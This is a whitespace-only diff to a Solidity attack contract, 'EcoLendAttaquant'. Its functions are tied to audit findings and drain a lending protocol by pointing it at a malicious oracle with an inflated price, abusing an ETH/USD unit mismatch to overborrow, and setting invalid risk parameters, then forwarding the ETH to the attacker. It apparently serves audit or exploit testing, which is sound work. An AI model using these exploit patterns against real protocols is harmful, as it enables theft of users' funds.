@@ -1,4 +1,3 @@
-
 // SPDX-License-Identifier: MIT
 pragma solidity 0.8.20;
 
@@ -57,11 +56,11 @@ contract EcoLendAttaquant {
 
     /// @notice [F-02] Points EcoLend at a malicious oracle, inflates ETH price,
     ///         deposits minimal collateral, borrows, and forwards the borrowed ETH.
-    function attackF02_inflateOracleAndDrain(
-        address maliciousOracle,
-        uint256 fakePrice,
-        uint256 borrowAmount
-    ) external payable onlyAttacker {
+    function attackF02_inflateOracleAndDrain(address maliciousOracle, uint256 fakePrice, uint256 borrowAmount)
+        external
+        payable
+        onlyAttacker
+    {
         TARGET.modifierOracle(maliciousOracle);
         IMaliciousOracle(maliciousOracle).setPrice(fakePrice);
         TARGET.deposerGarantie{ value: msg.value }();
@@ -75,11 +74,7 @@ contract EcoLendAttaquant {
     }
 
     /// @notice [F-06] Sets invalid risk parameters.
-    function attackF06_setInvalidParameters(
-        uint256 newSeuil,
-        uint256 newRatio,
-        uint256 newTaux
-    ) external onlyAttacker {
+    function attackF06_setInvalidParameters(uint256 newSeuil, uint256 newRatio, uint256 newTaux) external onlyAttacker {
         TARGET.modifierSeuilLiquidation(newSeuil);
         TARGET.modifierRatioEmprunt(newRatio);
         TARGET.modifierTauxInteret(newTaux);
@@ -104,11 +99,7 @@ contract EcoLendAttaquant {
     // =========================================================================
 
     /// @notice [F-04] Exploits ETH/USD unit mismatch to borrow far above true collateral value.
-    function attackF04_overborrowUnitMismatch(uint256 borrowAmount)
-        external
-        payable
-        onlyAttacker
-    {
+    function attackF04_overborrowUnitMismatch(uint256 borrowAmount) external payable onlyAttacker {
         TARGET.deposerGarantie{ value: msg.value }();
         TARGET.emprunter(borrowAmount);
         _forwardAllEthToAttacker();
@@ -131,8 +122,7 @@ contract EcoLendAttaquant {
 
             TARGET.deposerGarantie{ value: msg.value }();
 
-            uint256 borrowAmount =
-                (msg.value * TARGET.ratioEmpruntMax()) / 100;
+            uint256 borrowAmount = (msg.value * TARGET.ratioEmpruntMax()) / 100;
 
             if (borrowAmount == 0) revert F07InitialCollateralRequired();
 
@@ -147,5 +137,5 @@ contract EcoLendAttaquant {
         }
     }
 
-    receive() external payable {}
+    receive() external payable { }
 }
